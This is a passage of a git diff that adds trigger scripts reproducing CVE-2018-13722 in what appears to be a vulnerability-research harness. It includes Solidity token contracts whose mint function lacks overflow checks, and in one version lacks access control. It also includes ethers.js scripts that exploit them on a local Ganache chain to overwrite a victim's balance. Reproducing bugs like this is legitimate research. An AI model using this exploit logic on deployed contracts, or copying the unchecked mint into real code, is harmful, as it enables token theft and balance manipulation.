++# python scripts/plot_b1_cve.py "$OUTDIR"/output/result-dfa-impact/nodfa/* \
++#     > "$OUTDIR"/nodfa_b1_cve_count_data.txt
++
++echo "Done. All run artifacts are in $OUTDIR/"
+diff --git a/trigger-scripts/2018-13722.sol b/trigger-scripts/2018-13722.sol
+new file mode 100644
+index 0000000..609eebc
+--- /dev/null
++++ b/trigger-scripts/2018-13722.sol
+@@ -0,0 +1,410 @@
++/*
++ * ERC20 interface
++ * see https://github.com/ethereum/EIPs/issues/20
++ */
++contract ERC20 {
++  uint public totalSupply;
++  function balanceOf(address who) constant returns (uint);
++  function allowance(address owner, address spender) constant returns (uint);
++
++  function transfer(address to, uint value) returns (bool ok);
++  function transferFrom(address from, address to, uint value) returns (bool ok);
++  function approve(address spender, uint value) returns (bool ok);
++  event Transfer(address indexed from, address indexed to, uint value);
++  event Approval(address indexed owner, address indexed spender, uint value);
++}
++
++
++
++/**
++ * Math operations with safety checks
++ */
++contract SafeMath {
++  function safeMul(uint a, uint b) internal returns (uint) {
++    uint c = a * b;
++    assert(a == 0 || c / a == b);
++    return c;
++  }
++
++  function safeDiv(uint a, uint b) internal returns (uint) {
++    assert(b > 0);
++    uint c = a / b;
++    assert(a == b * c + a % b);
++    return c;
++  }
++
++  function safeSub(uint a, uint b) internal returns (uint) {
++    assert(b <= a);
++    return a - b;
++  }
++
++  function safeAdd(uint a, uint b) internal returns (uint) {
++    uint c = a + b;
++    assert(c>=a && c>=b);
++    return c;
++  }
++
++  function max64(uint64 a, uint64 b) internal constant returns (uint64) {
++    return a >= b ? a : b;
++  }
++
++  function min64(uint64 a, uint64 b) internal constant returns (uint64) {
++    return a < b ? a : b;
++  }
++
++  function max256(uint256 a, uint256 b) internal constant returns (uint256) {
++    return a >= b ? a : b;
++  }
++
++  function min256(uint256 a, uint256 b) internal constant returns (uint256) {
++    return a < b ? a : b;
++  }
++
++  function assert(bool assertion) internal {
++    if (!assertion) {
++      throw;
++    }
++  }
++}
++
++
++
++/**
++ * Standard ERC20 token with Short Hand Attack and approve() race condition mitigation.
++ *
++ * Based on code by FirstBlood:
++ * https://github.com/Firstbloodio/token/blob/master/smart_contract/FirstBloodToken.sol
++ */
++contract StandardToken is ERC20, SafeMath {
++
++  /* Token supply got increased and a new owner received these tokens */
++  event Minted(address receiver, uint amount);
++
++  /* Actual balances of token holders */
++  mapping(address => uint) balances;
++
++  /* approve() allowances */
++  mapping (address => mapping (address => uint)) allowed;
++
++  /**
++   *
++   * Fix for the ERC20 short address attack
++   *
++   * http://vessenes.com/the-erc20-short-address-attack-explained/
++   */
++  modifier onlyPayloadSize(uint size) {
++     if(msg.data.length != size + 4) {
++       throw;
++     }
++     _;
++  }
++
++  function transfer(address _to, uint _value) onlyPayloadSize(2 * 32) returns (bool success) {
++    balances[msg.sender] = safeSub(balances[msg.sender], _value);
++    balances[_to] = safeAdd(balances[_to], _value);
++    Transfer(msg.sender, _to, _value);
++    return true;
++  }
++
++  function transferFrom(address _from, address _to, uint _value) returns (bool success) {
++    uint _allowance = allowed[_from][msg.sender];
++
++    // Check is not needed because safeSub(_allowance, _value) will already throw if this condition is not met
++    // if (_value > _allowance) throw;
++
++    balances[_to] = safeAdd(balances[_to], _value);
++    balances[_from] = safeSub(balances[_from], _value);
++    allowed[_from][msg.sender] = safeSub(_allowance, _value);
++    Transfer(_from, _to, _value);
++    return true;
++  }
++
++  function balanceOf(address _owner) constant returns (uint balance) {
++    return balances[_owner];
++  }
++
++  function approve(address _spender, uint _value) returns (bool success) {
++
++    // To change the approve amount you first have to reduce the addresses`
++    //  allowance to zero by calling `approve(_spender, 0)` if it is not
++    //  already 0 to mitigate the race condition described here:
++    //  https://github.com/ethereum/EIPs/issues/20#issuecomment-263524729
++    if ((_value != 0) && (allowed[msg.sender][_spender] != 0)) throw;
++
++    allowed[msg.sender][_spender] = _value;
++    Approval(msg.sender, _spender, _value);
++    return true;
++  }
++
++  function allowance(address _owner, address _spender) constant returns (uint remaining) {
++    return allowed[_owner][_spender];
++  }
++
++  /**
++   * Atomic increment of approved spending
++   *
++   * Works around https://github.com/ethereum/EIPs/issues/20#issuecomment-263524729
++   *
++   */
++  function addApproval(address _spender, uint _addedValue)
++  onlyPayloadSize(2 * 32)
++  returns (bool success) {
++      uint oldValue = allowed[msg.sender][_spender];
++      allowed[msg.sender][_spender] = safeAdd(oldValue, _addedValue);
++      Approval(msg.sender, _spender, allowed[msg.sender][_spender]);
++      return true;
++  }
++
++  /**
++   * Atomic decrement of approved spending.
++   *
++   * Works around https://github.com/ethereum/EIPs/issues/20#issuecomment-263524729
++   */
++  function subApproval(address _spender, uint _subtractedValue)
++  onlyPayloadSize(2 * 32)
++  returns (bool success) {
++
++      uint oldVal = allowed[msg.sender][_spender];
++
++      if (_subtractedValue > oldVal) {
++          allowed[msg.sender][_spender] = 0;
++      } else {
++          allowed[msg.sender][_spender] = safeSub(oldVal, _subtractedValue);
++      }
++      Approval(msg.sender, _spender, allowed[msg.sender][_spender]);
++      return true;
++  }
++
++}
++
++
++
++contract BurnableToken is StandardToken {
++
++  address public constant BURN_ADDRESS = 0;
++
++  /** How many tokens we burned */
++  event Burned(address burner, uint burnedAmount);
++
++  /**
++   * Burn extra tokens from a balance.
++   *
++   */
++  function burn(uint burnAmount) {
++    address burner = msg.sender;
++    balances[burner] = safeSub(balances[burner], burnAmount);
++    totalSupply = safeSub(totalSupply, burnAmount);
++    Burned(burner, burnAmount);
++  }
++}
++
++
++
++
++
++/**
++ * Upgrade agent interface inspired by Lunyr.
++ *
++ * Upgrade agent transfers tokens to a new contract.
++ * Upgrade agent itself can be the token contract, or just a middle man contract doing the heavy lifting.
++ */
++contract UpgradeAgent {
++
++  uint public originalSupply;
++
++  /** Interface marker */
++  function isUpgradeAgent() public constant returns (bool) {
++    return true;
++  }
++
++  function upgradeFrom(address _from, uint256 _value) public;
++
++}
++
++
++/**
++ * A token upgrade mechanism where users can opt-in amount of tokens to the next smart contract revision.
++ *
++ * First envisioned by Golem and Lunyr projects.
++ */
++contract UpgradeableToken is StandardToken {
++
++  /** Contract / person who can set the upgrade path. This can be the same as team multisig wallet, as what it is with its default value. */
++  address public upgradeMaster;
++
++  /** The next contract where the tokens will be migrated. */
++  UpgradeAgent public upgradeAgent;
++
++  /** How many tokens we have upgraded by now. */
++  uint256 public totalUpgraded;
++
++  /**
++   * Upgrade states.
++   *
++   * - NotAllowed: The child contract has not reached a condition where the upgrade can bgun
++   * - WaitingForAgent: Token allows upgrade, but we don't have a new agent yet
++   * - ReadyToUpgrade: The agent is set, but not a single token has been upgraded yet
++   * - Upgrading: Upgrade agent is set and the balance holders can upgrade their tokens
++   *
++   */
++  enum UpgradeState {Unknown, NotAllowed, WaitingForAgent, ReadyToUpgrade, Upgrading}
++
++  /**
++   * Somebody has upgraded some of his tokens.
++   */
++  event Upgrade(address indexed _from, address indexed _to, uint256 _value);
++
++  /**
++   * New upgrade agent available.
++   */
++  event UpgradeAgentSet(address agent);
++
++  /**
++   * Do not allow construction without upgrade master set.
++   */
++  function UpgradeableToken(address _upgradeMaster) {
++    upgradeMaster = _upgradeMaster;
++  }
++
++  /**
++   * Allow the token holder to upgrade some of their tokens to a new contract.
++   */
++  function upgrade(uint256 value) public {
++
++      UpgradeState state = getUpgradeState();
++      if(!(state == UpgradeState.ReadyToUpgrade || state == UpgradeState.Upgrading)) {
++        // Called in a bad state
++        throw;
++      }
++
++      // Validate input value.
++      if (value == 0) throw;
++
++      balances[msg.sender] = safeSub(balances[msg.sender], value);
++
++      // Take tokens out from circulation
++      totalSupply = safeSub(totalSupply, value);
++      totalUpgraded = safeAdd(totalUpgraded, value);
++
++      // Upgrade agent reissues the tokens
++      upgradeAgent.upgradeFrom(msg.sender, value);
++      Upgrade(msg.sender, upgradeAgent, value);
++  }
++
++  /**
++   * Set an upgrade agent that handles
++   */
++  function setUpgradeAgent(address agent) external {
++
++      if(!canUpgrade()) {
++        // The token is not yet in a state that we could think upgrading
++        throw;
++      }
++
++      if (agent == 0x0) throw;
++      // Only a master can designate the next agent
++      if (msg.sender != upgradeMaster) throw;
++      // Upgrade has already begun for an agent
++      if (getUpgradeState() == UpgradeState.Upgrading) throw;
++
++      upgradeAgent = UpgradeAgent(agent);
++
++      // Bad interface
++      if(!upgradeAgent.isUpgradeAgent()) throw;
++      // Make sure that token supplies match in source and target
++      if (upgradeAgent.originalSupply() != totalSupply) throw;
++
++      UpgradeAgentSet(upgradeAgent);
++  }
++
++  /**
++   * Get the state of the token upgrade.
++   */
++  function getUpgradeState() public constant returns(UpgradeState) {
++    if(!canUpgrade()) return UpgradeState.NotAllowed;
++    else if(address(upgradeAgent) == 0x00) return UpgradeState.WaitingForAgent;
++    else if(totalUpgraded == 0) return UpgradeState.ReadyToUpgrade;
++    else return UpgradeState.Upgrading;
++  }
++
++  /**
++   * Change the upgrade master.
++   *
++   * This allows us to set a new owner for the upgrade mechanism.
++   */
++  function setUpgradeMaster(address master) public {
++      if (master == 0x0) throw;
++      if (msg.sender != upgradeMaster) throw;
++      upgradeMaster = master;
++  }
++
++  /**
++   * Child contract can enable to provide the condition when the upgrade can begun.
++   */
++  function canUpgrade() public constant returns(bool) {
++     return true;
++  }
++
++}
++
++
++contract HYIPToken is BurnableToken, UpgradeableToken {
++
++  string public name;
++  string public symbol;
++  uint public decimals;
++  address public owner;
++
++  /** List of agents that are allowed to create new tokens */
++  mapping (address => bool) public mintAgents;
++
++  event MintingAgentChanged(address addr, bool state);
++
++  /**
++   * Create new tokens and allocate them to an address..
++   *
++   * Only callably by a crowdsale contract (mint agent).
++   */
++  function mint(address receiver, uint amount) onlyMintAgent public {
++    totalSupply = totalSupply + amount;
++    balances[receiver] = balances[receiver] + amount;
++
++    // This will make the mint transaction apper in EtherScan.io
++    // We can remove this after there is a standardized minting event
++    Transfer(0, receiver, amount);
++  }
++
++  /**
++   * Owner can allow a crowdsale contract to mint new tokens.
++   */
++  function setMintAgent(address addr, bool state) onlyOwner public {
++    mintAgents[addr] = state;
++    MintingAgentChanged(addr, state);
++  }
++
++  modifier onlyMintAgent() {
++    // Only crowdsale contracts are allowed to mint new tokens
++    if(!mintAgents[msg.sender]) {
++        throw;
++    }
++    _;
++  }
++
++  modifier onlyOwner() {
++    if (msg.sender != owner) {
++      throw;
++    }
++    _;
++  }
++
++  function HYIPToken(address _owner, string _name, string _symbol, uint _totalSupply, uint _decimals) UpgradeableToken(_owner) {
++    name = _name;
++    symbol = _symbol;
++    totalSupply = _totalSupply;
++    decimals = _decimals;
++
++    // Allocate initial balance to the owner
++    balances[_owner] = _totalSupply;
++    owner = _owner;
++  }
++}
+diff --git a/trigger-scripts/control-2018-13722.js b/trigger-scripts/control-2018-13722.js
+new file mode 100644
+index 0000000..832a37b
+--- /dev/null
++++ b/trigger-scripts/control-2018-13722.js
+@@ -0,0 +1,108 @@
++const ethers = require("ethers");
++const fs = require("fs");
++const solc = require("solc");
++
++const source = fs.readFileSync("./control-2018-13722.sol", "utf8");
++
++const compiled = solc.compile(source, 1);
++const contractName = Object.keys(compiled.contracts).find(name => name.includes("HYIPToken"));
++const abi = JSON.parse(compiled.contracts[contractName].interface);
++const bytecode = "0x" + compiled.contracts[contractName].bytecode;
++
++async function main() {
++	
++	// console.log("Using contract:", contractName);
++	// console.log(abi.filter(entry => entry.type === "constructor"));
++
++	const provider = new ethers.providers.JsonRpcProvider("http://127.0.0.1:8545");
++
++	try {
++		const network = await provider.getNetwork();
++		const blockNumber = await provider.getBlockNumber();
++		console.log(`Connected to Ganache! Network Chain ID: ${network.chainId}, Current Block: ${blockNumber}`);
++	} catch (error) {
++		console.error("Failed to connect to Ganache network:", error.message);
++	}
++
++	// setup accounts using pre-funded Ganache accounts
++	const owner = provider.getSigner(0);
++	// const mintAgent = provider.getSigner(1);
++	const attacker = provider.getSigner(1);
++	const victim = provider.getSigner(2);
++
++	const factory = new ethers.ContractFactory(abi, bytecode, owner);
++	// const contract = await factory.deploy();
++	const contract = await factory.deploy(
++	 	await owner.getAddress(),
++	 	"HYIPToken",
++	 	"HYIP",
++	 	1000000,
++	 	18
++	);
++	await contract.deployed();
++
++	console.log("Solidity contract deployed at:", contract.address);
++	// console.log("Owner is:", await contract.owner());
++	// console.log("Expected:", await owner.getAddress());
++
++
++	console.log("");
++
++
++	// ATTACK SEQUENCE TRANSACTION 1 - OWNER IN THIS SCENARIO IS *** NOT *** THE SAME ADDRESS AS ATTACKER
++	console.log("Performing setMintAgent() account init transaction...\n");
++	const transaction1 = await contract.connect(owner).setMintAgent(await owner.getAddress(), true);
++
++	console.log("Transaction1 Hash:");
++	console.log(await transaction1.wait());
++	console.log("")
++
++	
++
++	// PRE-ATTACK SETUP TRANSACTION 2
++	const victim_start_balance = 123456789;
++	console.log(`Performing mint(victim, starting_balance) balance init transaction with balance ${victim_start_balance}...\n`);
++
++	const transaction_pre = await contract.connect(owner).mint(await victim.getAddress(), victim_start_balance);
++
++	console.log("Transaction2 Hash:");
++	console.log(await transaction_pre.wait());
++	console.log("");
++
++	console.log("Victim starting balance:", await contract.balanceOf(await victim.getAddress()));
++
++
++
++	// CALCULATE AMOUNT NEEDED TO OVERFLOW VICTIM BALANCE TO target BALANCE AMOUNT
++	const MAX_UINT256 = ethers.BigNumber.from(2).pow(256);
++	const current = await contract.balanceOf(await victim.getAddress());
++	const target = ethers.BigNumber.from(1);
++
++	let amount = target.sub(current);
++	if (amount.isNegative()) {
++		amount = amount.add(MAX_UINT256);
++	}
++
++	console.log("Victim target balance:", target);
++	console.log("Amount needed to trigger overflow:", amount);
++
++
++	console.log("");
++
++
++	// ATTACK SEQUENCE TRANSACTION 3
++	console.log("Attacker (not mintAgent) performing mint(victim, amount) overflow transaction...\n");
++
++	const transaction3 = await contract.connect(attacker).mint(victim.getAddress(), amount);
++
++	console.log("Transaction3 Hash:");
++	console.log(await transaction3.wait());
++	console.log("");
++
++
++
++	console.log("victim ending balance:", await contract.balanceOf(await victim.getAddress()));
++
++}
++
++main().catch(console.error);
+diff --git a/trigger-scripts/control-2018-13722.sol b/trigger-scripts/control-2018-13722.sol
+new file mode 100644
+index 0000000..6f350ce
+--- /dev/null
++++ b/trigger-scripts/control-2018-13722.sol
+@@ -0,0 +1,410 @@
++/*
++ * ERC20 interface
++ * see https://github.com/ethereum/EIPs/issues/20
++ */
++contract ERC20 {
++  uint public totalSupply;
++  function balanceOf(address who) constant returns (uint);
++  function allowance(address owner, address spender) constant returns (uint);
++
++  function transfer(address to, uint value) returns (bool ok);
++  function transferFrom(address from, address to, uint value) returns (bool ok);
++  function approve(address spender, uint value) returns (bool ok);
++  event Transfer(address indexed from, address indexed to, uint value);
++  event Approval(address indexed owner, address indexed spender, uint value);
++}
++
++
++
++/**
++ * Math operations with safety checks
++ */
++contract SafeMath {
++  function safeMul(uint a, uint b) internal returns (uint) {
++    uint c = a * b;
++    assert(a == 0 || c / a == b);
++    return c;
++  }
++
++  function safeDiv(uint a, uint b) internal returns (uint) {
++    assert(b > 0);
++    uint c = a / b;
++    assert(a == b * c + a % b);
++    return c;
++  }
++
++  function safeSub(uint a, uint b) internal returns (uint) {
++    assert(b <= a);
++    return a - b;
++  }
++
++  function safeAdd(uint a, uint b) internal returns (uint) {
++    uint c = a + b;
++    assert(c>=a && c>=b);
++    return c;
++  }
++
++  function max64(uint64 a, uint64 b) internal constant returns (uint64) {
++    return a >= b ? a : b;
++  }
++
++  function min64(uint64 a, uint64 b) internal constant returns (uint64) {
++    return a < b ? a : b;
++  }
++
++  function max256(uint256 a, uint256 b) internal constant returns (uint256) {
++    return a >= b ? a : b;
++  }
++
++  function min256(uint256 a, uint256 b) internal constant returns (uint256) {
++    return a < b ? a : b;
++  }
++
++  function assert(bool assertion) internal {
++    if (!assertion) {
++      throw;
++    }
++  }
++}
++
++
++
++/**
++ * Standard ERC20 token with Short Hand Attack and approve() race condition mitigation.
++ *
++ * Based on code by FirstBlood:
++ * https://github.com/Firstbloodio/token/blob/master/smart_contract/FirstBloodToken.sol
++ */
++contract StandardToken is ERC20, SafeMath {
++
++  /* Token supply got increased and a new owner received these tokens */
++  event Minted(address receiver, uint amount);
++
++  /* Actual balances of token holders */
++  mapping(address => uint) balances;
++
++  /* approve() allowances */
++  mapping (address => mapping (address => uint)) allowed;
++
++  /**
++   *
++   * Fix for the ERC20 short address attack
++   *
++   * http://vessenes.com/the-erc20-short-address-attack-explained/
++   */
++  modifier onlyPayloadSize(uint size) {
++     if(msg.data.length != size + 4) {
++       throw;
++     }
++     _;
++  }
++
++  function transfer(address _to, uint _value) onlyPayloadSize(2 * 32) returns (bool success) {
++    balances[msg.sender] = safeSub(balances[msg.sender], _value);
++    balances[_to] = safeAdd(balances[_to], _value);
++    Transfer(msg.sender, _to, _value);
++    return true;
++  }
++
++  function transferFrom(address _from, address _to, uint _value) returns (bool success) {
++    uint _allowance = allowed[_from][msg.sender];
++
++    // Check is not needed because safeSub(_allowance, _value) will already throw if this condition is not met
++    // if (_value > _allowance) throw;
++
++    balances[_to] = safeAdd(balances[_to], _value);
++    balances[_from] = safeSub(balances[_from], _value);
++    allowed[_from][msg.sender] = safeSub(_allowance, _value);
++    Transfer(_from, _to, _value);
++    return true;
++  }
++
++  function balanceOf(address _owner) constant returns (uint balance) {
++    return balances[_owner];
++  }
++
++  function approve(address _spender, uint _value) returns (bool success) {
++
++    // To change the approve amount you first have to reduce the addresses`
++    //  allowance to zero by calling `approve(_spender, 0)` if it is not
++    //  already 0 to mitigate the race condition described here:
++    //  https://github.com/ethereum/EIPs/issues/20#issuecomment-263524729
++    if ((_value != 0) && (allowed[msg.sender][_spender] != 0)) throw;
++
++    allowed[msg.sender][_spender] = _value;
++    Approval(msg.sender, _spender, _value);
++    return true;
++  }
++
++  function allowance(address _owner, address _spender) constant returns (uint remaining) {
++    return allowed[_owner][_spender];
++  }
++
++  /**
++   * Atomic increment of approved spending
++   *
++   * Works around https://github.com/ethereum/EIPs/issues/20#issuecomment-263524729
++   *
++   */
++  function addApproval(address _spender, uint _addedValue)
++  onlyPayloadSize(2 * 32)
++  returns (bool success) {
++      uint oldValue = allowed[msg.sender][_spender];
++      allowed[msg.sender][_spender] = safeAdd(oldValue, _addedValue);
++      Approval(msg.sender, _spender, allowed[msg.sender][_spender]);
++      return true;
++  }
++
++  /**
++   * Atomic decrement of approved spending.
++   *
++   * Works around https://github.com/ethereum/EIPs/issues/20#issuecomment-263524729
++   */
++  function subApproval(address _spender, uint _subtractedValue)
++  onlyPayloadSize(2 * 32)
++  returns (bool success) {
++
++      uint oldVal = allowed[msg.sender][_spender];
++
++      if (_subtractedValue > oldVal) {
++          allowed[msg.sender][_spender] = 0;
++      } else {
++          allowed[msg.sender][_spender] = safeSub(oldVal, _subtractedValue);
++      }
++      Approval(msg.sender, _spender, allowed[msg.sender][_spender]);
++      return true;
++  }
++
++}
++
++
++
++contract BurnableToken is StandardToken {
++
++  address public constant BURN_ADDRESS = 0;
++
++  /** How many tokens we burned */
++  event Burned(address burner, uint burnedAmount);
++
++  /**
++   * Burn extra tokens from a balance.
++   *
++   */
++  function burn(uint burnAmount) {
++    address burner = msg.sender;
++    balances[burner] = safeSub(balances[burner], burnAmount);
++    totalSupply = safeSub(totalSupply, burnAmount);
++    Burned(burner, burnAmount);
++  }
++}
++
++
++
++
++
++/**
++ * Upgrade agent interface inspired by Lunyr.
++ *
++ * Upgrade agent transfers tokens to a new contract.
++ * Upgrade agent itself can be the token contract, or just a middle man contract doing the heavy lifting.
++ */
++contract UpgradeAgent {
++
++  uint public originalSupply;
++
++  /** Interface marker */
++  function isUpgradeAgent() public constant returns (bool) {
++    return true;
++  }
++
++  function upgradeFrom(address _from, uint256 _value) public;
++
++}
++
++
++/**
++ * A token upgrade mechanism where users can opt-in amount of tokens to the next smart contract revision.
++ *
++ * First envisioned by Golem and Lunyr projects.
++ */
++contract UpgradeableToken is StandardToken {
++
++  /** Contract / person who can set the upgrade path. This can be the same as team multisig wallet, as what it is with its default value. */
++  address public upgradeMaster;
++
++  /** The next contract where the tokens will be migrated. */
++  UpgradeAgent public upgradeAgent;
++
++  /** How many tokens we have upgraded by now. */
++  uint256 public totalUpgraded;
++
++  /**
++   * Upgrade states.
++   *
++   * - NotAllowed: The child contract has not reached a condition where the upgrade can bgun
++   * - WaitingForAgent: Token allows upgrade, but we don't have a new agent yet
++   * - ReadyToUpgrade: The agent is set, but not a single token has been upgraded yet
++   * - Upgrading: Upgrade agent is set and the balance holders can upgrade their tokens
++   *
++   */
++  enum UpgradeState {Unknown, NotAllowed, WaitingForAgent, ReadyToUpgrade, Upgrading}
++
++  /**
++   * Somebody has upgraded some of his tokens.
++   */
++  event Upgrade(address indexed _from, address indexed _to, uint256 _value);
++
++  /**
++   * New upgrade agent available.
++   */
++  event UpgradeAgentSet(address agent);
++
++  /**
++   * Do not allow construction without upgrade master set.
++   */
++  function UpgradeableToken(address _upgradeMaster) {
++    upgradeMaster = _upgradeMaster;
++  }
++
++  /**
++   * Allow the token holder to upgrade some of their tokens to a new contract.
++   */
++  function upgrade(uint256 value) public {
++
++      UpgradeState state = getUpgradeState();
++      if(!(state == UpgradeState.ReadyToUpgrade || state == UpgradeState.Upgrading)) {
++        // Called in a bad state
++        throw;
++      }
++
++      // Validate input value.
++      if (value == 0) throw;
++
++      balances[msg.sender] = safeSub(balances[msg.sender], value);
++
++      // Take tokens out from circulation
++      totalSupply = safeSub(totalSupply, value);
++      totalUpgraded = safeAdd(totalUpgraded, value);
++
++      // Upgrade agent reissues the tokens
++      upgradeAgent.upgradeFrom(msg.sender, value);
++      Upgrade(msg.sender, upgradeAgent, value);
++  }
++
++  /**
++   * Set an upgrade agent that handles
++   */
++  function setUpgradeAgent(address agent) external {
++
++      if(!canUpgrade()) {
++        // The token is not yet in a state that we could think upgrading
++        throw;
++      }
++
++      if (agent == 0x0) throw;
++      // Only a master can designate the next agent
++      if (msg.sender != upgradeMaster) throw;
++      // Upgrade has already begun for an agent
++      if (getUpgradeState() == UpgradeState.Upgrading) throw;
++
++      upgradeAgent = UpgradeAgent(agent);
++
++      // Bad interface
++      if(!upgradeAgent.isUpgradeAgent()) throw;
++      // Make sure that token supplies match in source and target
++      if (upgradeAgent.originalSupply() != totalSupply) throw;
++
++      UpgradeAgentSet(upgradeAgent);
++  }
++
++  /**
++   * Get the state of the token upgrade.
++   */
++  function getUpgradeState() public constant returns(UpgradeState) {
++    if(!canUpgrade()) return UpgradeState.NotAllowed;
++    else if(address(upgradeAgent) == 0x00) return UpgradeState.WaitingForAgent;
++    else if(totalUpgraded == 0) return UpgradeState.ReadyToUpgrade;
++    else return UpgradeState.Upgrading;
++  }
++
++  /**
++   * Change the upgrade master.
++   *
++   * This allows us to set a new owner for the upgrade mechanism.
++   */
++  function setUpgradeMaster(address master) public {
++      if (master == 0x0) throw;
++      if (msg.sender != upgradeMaster) throw;
++      upgradeMaster = master;
++  }
++
++  /**
++   * Child contract can enable to provide the condition when the upgrade can begun.
++   */
++  function canUpgrade() public constant returns(bool) {
++     return true;
++  }
++
++}
++
++
++contract HYIPToken is BurnableToken, UpgradeableToken {
++
++  string public name;
++  string public symbol;
++  uint public decimals;
++  address public owner;
++
++  /** List of agents that are allowed to create new tokens */
++  mapping (address => bool) public mintAgents;
++
++  event MintingAgentChanged(address addr, bool state);
++
++  /**
++   * Create new tokens and allocate them to an address..
++   *
++   * Only callably by a crowdsale contract (mint agent).
++   */
++  function mint(address receiver, uint amount) public {
++    totalSupply = totalSupply + amount;
++    balances[receiver] = balances[receiver] + amount;
++
++    // This will make the mint transaction apper in EtherScan.io
++    // We can remove this after there is a standardized minting event
++    Transfer(0, receiver, amount);
++  }
++
++  /**
++   * Owner can allow a crowdsale contract to mint new tokens.
++   */
++  function setMintAgent(address addr, bool state) onlyOwner public {
++    mintAgents[addr] = state;
++    MintingAgentChanged(addr, state);
++  }
++
++  modifier onlyMintAgent() {
++    // Only crowdsale contracts are allowed to mint new tokens
++    if(!mintAgents[msg.sender]) {
++        throw;
++    }
++    _;
++  }
++
++  modifier onlyOwner() {
++    if (msg.sender != owner) {
++      throw;
++    }
++    _;
++  }
++
++  function HYIPToken(address _owner, string _name, string _symbol, uint _totalSupply, uint _decimals) UpgradeableToken(_owner) {
++    name = _name;
++    symbol = _symbol;
++    totalSupply = _totalSupply;
++    decimals = _decimals;
++
++    // Allocate initial balance to the owner
++    balances[_owner] = _totalSupply;
++    owner = _owner;
++  }
++}
+diff --git a/trigger-scripts/trigger-2018-13722.js b/trigger-scripts/trigger-2018-13722.js
+new file mode 100644
+index 0000000..e6076da
+--- /dev/null
++++ b/trigger-scripts/trigger-2018-13722.js
+@@ -0,0 +1,107 @@
++const ethers = require("ethers");
++const fs = require("fs");
++const solc = require("solc");
++
++const source = fs.readFileSync("./2018-13722.sol", "utf8");
++
++const compiled = solc.compile(source, 1);
++const contractName = Object.keys(compiled.contracts).find(name => name.includes("HYIPToken"));
++const abi = JSON.parse(compiled.contracts[contractName].interface);
++const bytecode = "0x" + compiled.contracts[contractName].bytecode;
++
++async function main() {
++	
++	// console.log("Using contract:", contractName);
++	// console.log(abi.filter(entry => entry.type === "constructor"));
++
++	const provider = new ethers.providers.JsonRpcProvider("http://127.0.0.1:8545");
++
++	try {
++		const network = await provider.getNetwork();
++		const blockNumber = await provider.getBlockNumber();
++		console.log(`Connected to Ganache! Network Chain ID: ${network.chainId}, Current Block: ${blockNumber}`);
++	} catch (error) {
++		console.error("Failed to connect to Ganache network:", error.message);
++	}
++
++	// setup accounts using pre-funded Ganache accounts
++	const owner = provider.getSigner(0);
++	const mintAgent = provider.getSigner(1);
++	const victim = provider.getSigner(2);
++
++	const factory = new ethers.ContractFactory(abi, bytecode, owner);
++	// const contract = await factory.deploy();
++	const contract = await factory.deploy(
++	 	await owner.getAddress(),
++	 	"HYIPToken",
++	 	"HYIP",
++	 	1000000,
++	 	18
++	);
++	await contract.deployed();
++
++	console.log("Solidity contract deployed at:", contract.address);
++	// console.log("Owner is:", await contract.owner());
++	// console.log("Expected:", await owner.getAddress());
++
++
++	console.log("");
++
++
++	// ATTACK SEQUENCE TRANSACTION 1
++	console.log("Performing setMintAgent() account init transaction...\n");
++	const transaction1 = await contract.connect(owner).setMintAgent(await mintAgent.getAddress(), true);
++
++	console.log("Transaction1 Hash:");
++	console.log(await transaction1.wait());
++	console.log("")
++
++	
++
++	// PRE-ATTACK SETUP TRANSACTION 2
++	const victim_start_balance = 123456789;
++	console.log(`Performing mint(victim, starting_balance) balance init transaction with balance ${victim_start_balance}...\n`);
++
++	const transaction_pre = await contract.connect(mintAgent).mint(await victim.getAddress(), victim_start_balance);
++
++	console.log("Transaction2 Hash:");
++	console.log(await transaction_pre.wait());
++	console.log("");
++
++	console.log("Victim starting balance:", await contract.balanceOf(await victim.getAddress()));
++
++
++
++	// CALCULATE AMOUNT NEEDED TO OVERFLOW VICTIM BALANCE TO target BALANCE AMOUNT
++	const MAX_UINT256 = ethers.BigNumber.from(2).pow(256);
++	const current = await contract.balanceOf(await victim.getAddress());
++	const target = ethers.BigNumber.from(1);
++
++	let amount = target.sub(current);
++	if (amount.isNegative()) {
++		amount = amount.add(MAX_UINT256);
++	}
++
++	console.log("Victim target balance:", target);
++	console.log("Amount needed to trigger overflow:", amount);
++
++
++	console.log("");
++
++
++	// ATTACK SEQUENCE TRANSACTION 3
++	console.log("Performing mint(victim, amount) overflow transaction...\n");
++
++	const transaction3 = await contract.connect(mintAgent).mint(victim.getAddress(), amount);
++
++	console.log("Transaction3 Hash:");
++	console.log(await transaction3.wait());
++	console.log("");
++
++
++
++	console.log("victim ending balance:", await contract.balanceOf(await victim.getAddress()));
++
++}
++
++main().catch(console.error);
+diff --git a/trigger-scripts/variant-2018-13722.js b/trigger-scripts/variant-2018-13722.js
+new file mode 100644
+index 0000000..0c1d627
+--- /dev/null
++++ b/trigger-scripts/variant-2018-13722.js
+@@ -0,0 +1,114 @@
++const ethers = require("ethers");
++const fs = require("fs");
++const solc = require("solc");
++
++const source = fs.readFileSync("./variant-2018-13722.sol", "utf8");
++
++const compiled = solc.compile(source, 1);
++const contractName = Object.keys(compiled.contracts).find(name => name.includes("HYIPToken"));
++const abi = JSON.parse(compiled.contracts[contractName].interface);
++const bytecode = "0x" + compiled.contracts[contractName].bytecode;
++
++async function main() {
++	
++	// console.log("Using contract:", contractName);
++	// console.log(abi.filter(entry => entry.type === "constructor"));
++
++	const provider = new ethers.providers.JsonRpcProvider("http://127.0.0.1:8545");
++
++	try {
++		const network = await provider.getNetwork();
++		const blockNumber = await provider.getBlockNumber();
++		console.log(`Connected to Ganache! Network Chain ID: ${network.chainId}, Current Block: ${blockNumber}`);
++	} catch (error) {
++		console.error("Failed to connect to Ganache network:", error.message);
++	}
++
++	// setup accounts using pre-funded Ganache accounts
++	const owner = provider.getSigner(0);
++	const mintAgent = provider.getSigner(1);
++	const victim = provider.getSigner(2);
++
++	const factory = new ethers.ContractFactory(abi, bytecode, owner);
++	// const contract = await factory.deploy();
++	const contract = await factory.deploy(
++	 	await owner.getAddress(),
++	 	"HYIPToken",
++	 	"HYIP",
++	 	1000000,
++	 	18
++	);
++	await contract.deployed();
++
++	console.log("Solidity contract deployed at:", contract.address);
++	// console.log("Owner is:", await contract.owner());
++	// console.log("Expected:", await owner.getAddress());
++
++
++	console.log("");
++
++
++	// ATTACK SEQUENCE TRANSACTION 1
++	console.log("Performing setMintAgent() account init transaction...\n");
++	const transaction1 = await contract.connect(owner).setMintAgent(await mintAgent.getAddress(), true);
++
++	console.log("Transaction1 Hash:");
++	console.log(await transaction1.wait());
++	console.log("")
++
++	
++
++	// PRE-ATTACK SETUP TRANSACTION 2
